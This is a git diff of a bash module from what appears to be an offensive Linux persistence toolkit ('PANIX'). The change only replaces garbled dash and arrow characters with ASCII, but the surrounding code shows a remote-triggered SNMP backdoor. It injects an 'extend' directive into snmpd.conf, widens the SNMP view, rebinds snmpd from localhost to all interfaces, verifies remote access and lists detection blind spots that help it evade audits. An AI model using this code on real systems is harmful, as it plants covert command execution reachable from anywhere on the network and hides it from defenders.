@@ -14,8 +14,8 @@ setup_snmp() {
 	# This is REMOTE-NETWORK-TRIGGERED persistence:
 	#   - Attacker queries a specific OID from anywhere on the network
 	#   - snmpd runs the script and returns its stdout as the SNMP value
-	#   - Zero processes until triggered ΓÇö completely dormant
-	#   - Works over UDP (port 161) ΓÇö no TCP connection to trace
+	#   - Zero processes until triggered - completely dormant
+	#   - Works over UDP (port 161) - no TCP connection to trace
 	#
 	# How it works:
 	#   - NET-SNMP `extend` directive maps a name to a command
@@ -319,7 +319,7 @@ PAYLOAD_EOF
 				cp -p "${snmpd_conf}.panix.bak" "$snmpd_conf"
 				echo "[*] Restored clean config from backup."
 			else
-				# Backup is also dirty ΓÇö manual cleanup
+				# Backup is also dirty - manual cleanup
 				sed -i '/# PANIX_SNMP_START/,/# PANIX_SNMP_END/d' "$snmpd_conf"
 				sed -i '/# PANIX_ORIGINAL_AGENT:/{ s/# PANIX_ORIGINAL_AGENT: //; }' "$snmpd_conf"
 				sed -i '/^agentAddress.*PANIX/d' "$snmpd_conf"
@@ -327,7 +327,7 @@ PAYLOAD_EOF
 				echo "[*] Cleaned up inline artifacts."
 			fi
 		else
-			# No backup ΓÇö manual cleanup
+			# No backup - manual cleanup
 			sed -i '/# PANIX_SNMP_START/,/# PANIX_SNMP_END/d' "$snmpd_conf"
 			sed -i '/# PANIX_ORIGINAL_AGENT:/{ s/# PANIX_ORIGINAL_AGENT: //; }' "$snmpd_conf"
 			sed -i '/^agentAddress.*udp:161/d' "$snmpd_conf"
@@ -338,7 +338,7 @@ PAYLOAD_EOF
 
 	# Now make a clean backup
 	cp -p "$snmpd_conf" "${snmpd_conf}.panix.bak"
-	echo "[*] Backed up $snmpd_conf ΓåÆ ${snmpd_conf}.panix.bak"
+	echo "[*] Backed up $snmpd_conf -> ${snmpd_conf}.panix.bak"
 
 	# ================================================================
 	# Step 7: Fix SNMP view restriction
@@ -374,7 +374,7 @@ PAYLOAD_EOF
 			last_view_line=$(grep -nE "^\s*view\s+${restricted_view}\s+" "$snmpd_conf" | tail -1 | cut -d: -f1)
 
 			if [[ -n "$last_view_line" ]]; then
-				# NOTE: no inline comment ΓÇö snmpd treats # after whitespace
+				# NOTE: no inline comment - snmpd treats # after whitespace
 				# inconsistently across versions; keep the line clean.
 				sed -i "${last_view_line}a\\
 view   ${restricted_view}  included   .1.3.6.1.4.1.8072.1.3" "$snmpd_conf"
@@ -387,7 +387,7 @@ view   ${restricted_view}  included   .1.3.6.1.4.1.8072.1.3" "$snmpd_conf"
 	fi
 
 	# ================================================================
-	# Step 8: Fix agentAddress (localhost-only ΓåÆ all interfaces)
+	# Step 8: Fix agentAddress (localhost-only -> all interfaces)
 	# ================================================================
 	#
 	# Debian/Ubuntu defaults bind snmpd to localhost only:
@@ -457,7 +457,7 @@ agentAddress udp:161" "$snmpd_conf"
 	# ================================================================
 
 	if grep -q "PANIX_SNMP_START" "$snmpd_conf" 2>/dev/null; then
-		echo "[!] Extend directive already injected ΓÇö skipping."
+		echo "[!] Extend directive already injected - skipping."
 	else
 		cat >> "$snmpd_conf" << SNMPEOF
 
@@ -509,7 +509,7 @@ SNMPEOF2
 
 				if systemctl is-active snmpd &>/dev/null; then
 					echo "[+] snmpd started with extend only (no view/agent changes)."
-					echo "[!] Note: view/agent fixes could not be applied ΓÇö you may"
+					echo "[!] Note: view/agent fixes could not be applied - you may"
 					echo "    need to manually adjust snmpd.conf for remote access."
 					snmpd_started=1
 					view_fixed=0
@@ -539,28 +539,28 @@ SNMPEOF2
 			local verify_output
 			verify_output=$(snmpwalk -v2c -c "$community" localhost .1.3.6.1.4.1.8072.1.3.2 2>&1 | head -5)
 			if echo "$verify_output" | grep -qi "health-check\|nsExtend\|STRING"; then
-				echo "[+] Verification PASSED ΓÇö extend OID is accessible."
+				echo "[+] Verification PASSED - extend OID is accessible."
 				echo "    $verify_output" | head -2
 			elif echo "$verify_output" | grep -qi "No more variables\|End of MIB"; then
-				echo "[!] Verification FAILED ΓÇö extend OID is still blocked."
+				echo "[!] Verification FAILED - extend OID is still blocked."
 				echo "    The SNMP view may need manual adjustment."
 				echo "    Current output: $verify_output"
 				echo ""
 				echo "    Debug: check your snmpd.conf view and rocommunity lines:"
 				echo "    grep -E '(view|rocommunity|rwcommunity)' $snmpd_conf"
 			elif echo "$verify_output" | grep -qi "Timeout\|Error"; then
-				echo "[!] Verification FAILED ΓÇö snmpd not responding."
+				echo "[!] Verification FAILED - snmpd not responding."
 				echo "    Output: $verify_output"
 			else
 				echo "[*] Verification inconclusive. Output:"
 				echo "    $verify_output"
 			fi
 		else
-			echo "[*] snmpwalk not installed locally ΓÇö cannot auto-verify."
+			echo "[*] snmpwalk not installed locally - cannot auto-verify."
 			echo "    Install: sudo apt install snmp  (Debian/Ubuntu)"
 		fi
 	else
-		echo "[!] Skipping verification ΓÇö snmpd is not running."
+		echo "[!] Skipping verification - snmpd is not running."
 		echo "    Fix config issues, then: sudo systemctl start snmpd"
 	fi
 
@@ -606,7 +606,7 @@ SNMPEOF2
 	echo "[*] Detection blind spot:"
 	echo "    - snmpd.conf is rarely audited for persistence"
 	echo "    - extend directives look like legitimate monitoring"
-	echo "    - Trigger is UDP-based ΓÇö harder to log than TCP connections"
+	echo "    - Trigger is UDP-based - harder to log than TCP connections"
 	echo "    - No process visible until the OID is queried"
 	echo ""
 	echo "[*] If snmpwalk/snmpget is not installed on your attacker:"
